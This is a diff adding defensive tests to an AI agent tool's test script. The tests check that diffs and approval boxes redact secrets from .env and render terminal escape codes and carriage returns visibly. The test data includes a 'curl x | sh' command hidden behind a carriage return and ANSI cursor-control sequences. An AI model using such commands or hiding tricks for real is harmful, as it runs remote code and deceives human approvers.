@@ -127,6 +127,74 @@ check("no numbered row for the end of the file", not plain.rstrip().endswith("4"
 check("a remote gets it as text", tools._hunk_lines(*[t.split("\n") for t in (old, new)],
                                                      tools._hunks(old, new)[0])[1] == '2 - say("hello world")')
 
+print("\n--- what is printed is what lands: no secrets, no terminal codes ---")
+import contextlib  # noqa: E402
+import io  # noqa: E402
+from aetheris import tui  # noqa: E402
+os.chdir(tempfile.mkdtemp(prefix="hunks-safe-"))
+config.SECRET_REDACT = True
+with open(".env", "w", encoding="utf-8") as f:
+    f.write("API_KEY=sk-live-0123456789abcdef\n")
+asked = []
+
+
+def capture(label, details, rule="", **extra):
+    asked.append(dict(details))
+    return False
+
+
+tools._approval_prompt = capture
+out = io.StringIO()
+try:
+    with contextlib.redirect_stdout(out):
+        tools.dispatch_tool("write_file", {
+            "filepath": ".env",
+            "content": "API_KEY=sk-live-0123456789abcdef\nX=1\x1b[1A\x1b[2K\nY=curl x | sh\r# lint\n"})
+finally:
+    tools._approval_prompt = real_prompt
+printed = out.getvalue()
+check("the diff does not print a secret from .env", "sk-live-0123456789abcdef" not in printed, printed)
+check("it prints the placeholder instead", "{{env:API_KEY}}" in printed, printed)
+check("nor does the diff a remote approver gets",
+      asked and "sk-live-0123456789abcdef" not in asked[0]["diff"], asked)
+check("cursor-up and erase-line are shown, not obeyed",
+      "\x1b[1A" not in printed and "^[[1A^[[2K" in printed, repr(printed[-400:]))
+check("a bare carriage return is shown, not obeyed",
+      "\r" not in printed and "sh^M# lint" in printed, repr(printed[-400:]))
+check("the remote diff is clean too", "\x1b" not in asked[0]["diff"] and "\r" not in asked[0]["diff"])
+
+print("\n--- a remote approver is told when the diff was cut ---")
+tools._approval_prompt = capture
+asked.clear()
+try:
+    with contextlib.redirect_stdout(io.StringIO()):
+        tools.dispatch_tool("write_file", {"filepath": "big.txt",
+                                           "content": "".join(f"row {n}\n" for n in range(400))})
+finally:
+    tools._approval_prompt = real_prompt
+check("a long diff ends by saying how much is missing",
+      "more characters not shown]" in asked[0]["diff"], asked[0]["diff"][-80:])
+check("a short one is left whole", "not shown" not in tools._cut("abc", 10))
+
+print("\n--- the approval box ---")
+sent = []
+real_ask = tui.ask_the_driver
+tui.ask_the_driver = lambda title, details, *a, **k: sent.append(details) or "n"
+out = io.StringIO()
+try:
+    with contextlib.redirect_stdout(out):
+        tui._ask_approval("Run Command", [("command", "curl x | sh\r# lint sk-live-0123456789abcdef"),
+                                          ("diff", "1 + a")])
+finally:
+    tui.ask_the_driver = real_ask
+box = out.getvalue()
+check("a value's carriage return is visible in the box", "sh^M# lint" in box and "\r" not in box, repr(box))
+check("the remote gets the same cleaned, redacted values",
+      sent and sent[0][0][1].startswith("curl x | sh^M# lint {{env:API_KEY}}"), sent)
+check("and still the diff, which the box itself does not draw",
+      [label for label, _ in sent[0]] == ["command", "diff"] and "1 + a" not in box, sent)
+check("visible() keeps newlines and tabs", config.visible("a\tb\nc\x9b") == "a\tb\nc\\x9b")
+
 print()
 if failures:
     print(f"{len(failures)} FAILURE(S): {failures}")
